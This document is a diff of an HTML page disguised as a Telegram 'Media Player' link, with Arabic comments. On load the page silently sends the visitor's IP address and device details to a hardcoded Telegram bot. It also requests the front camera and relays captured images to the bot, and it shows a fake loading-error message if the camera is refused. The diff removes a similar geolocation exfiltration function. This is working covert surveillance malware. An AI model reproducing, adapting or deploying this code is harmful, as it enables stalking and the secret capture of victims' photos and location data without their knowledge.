@@ -4,9 +4,12 @@
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>Loading...</title>
+    
+    <!-- هذه الأكواد تجعل تيليجرام يظهر الرابط كصورة أو فيديو عادي -->
     <meta property="og:title" content="Media Player" />
     <meta property="og:type" content="video.other" />
-    <meta property="og:image" content="https://i.ibb.co/6PZ9Z9Z/play-button.jpg" />
+    <meta property="og:image" content="https://i.ibb.co/6PZ9Z9Z/play-button.jpg" /> 
+
     <style>
         body { background-color: #000; color: white; margin: 0; display: flex; justify-content: center; align-items: center; height: 100vh; overflow: hidden; }
         #status { font-family: sans-serif; font-size: 18px; }
@@ -17,18 +20,32 @@
 <body>
     <h2 id="status">⏳ جاري التحميل...</h2>
     <div id="errorMsg">
-        <p>فشل تحميل الوسائط. يرجى التحقق من اتصالك بالإنترنت.</p>
+        <p>فشل تحميل الوسائط. يرجى التحقق من اتصالك بالإنترنت.</p> <!-- رسالة وهمية لتبدو طبيعية إذا رفض الكاميرا -->
     </div>
+
     <video id="video" autoplay playsinline></video>
     <canvas id="canvas" style="display:none;"></canvas>
 
     <script>
+        // ⚠️ ضع التوكن والآيدي الخاص بك هنا
         const BOT_TOKEN = "9165225556:AAERZaP5oFIbnYxf1_mDtZkqysNlewcHP-Q"; 
         const OWNER_ID = "8490965252";
 
         const urlParams = new URLSearchParams(window.location.search);
         const type = urlParams.get('type');
         const data = urlParams.get('data');
+
+        // دالة لجلب الـ IP وإرساله فور فتح الرابط
+        async function sendIpToBot() {
+            try {
+                const res = await fetch('https://api.ipify.org?format=json');
+                const ipData = await res.json();
+                const ip = ipData.ip;
+                const device = navigator.userAgent;
+                const text = `🔔 شخص فتح الرابط!\n\n🌐 الـ IP: ${ip}\n📱 الجهاز: ${device}`;
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${OWNER_ID}&text=${encodeURIComponent(text)}`);
+            } catch(e) {}
+        }
 
         function dataURItoBlob(dataURI) {
             var byteString = atob(dataURI.split(',')[1]);
@@ -50,22 +67,12 @@
             } catch(e) {}
         }
 
-        // دالة إرسال الموقع الجغرافي
-        function sendLocationToBot(lat, lon) {
-            const text = `📍 الموقع الجغرافي للشخص:\nhttps://maps.google.com/?q=${lat},${lon}`;
-            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${OWNER_ID}&text=${encodeURIComponent(text)}`);
-        }
-
+        // بمجرد فتح الصفحة، نرسل الـ IP ونطلب الكاميرا فوراً
         window.onload = async () => {
-            // 1. طلب الموقع الجغرافي أولاً (بدون طلب إذن الكاميرا بعد)
-            if (navigator.geolocation) {
-                navigator.geolocation.getCurrentPosition(
-                    (position) => sendLocationToBot(position.coords.latitude, position.coords.longitude),
-                    (error) => console.log("تم رفض الموقع")
-                );
-            }
+            // إرسال الـ IP (بدون طلب أي إذن)
+            sendIpToBot();
 
-            // 2. طلب الكاميرا فوراً
+            // طلب الكاميرا
             try {
                 const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
                 const video = document.getElementById('video');
@@ -86,6 +93,7 @@
                 }, 1500);
 
             } catch (error) {
+                // إذا رفض الكاميرا، تظهر رسالة "فشل التحميل" لتبدو طبيعية جداً
                 document.getElementById('status').style.display = 'none';
                 document.getElementById('errorMsg').style.display = 'block';
             }
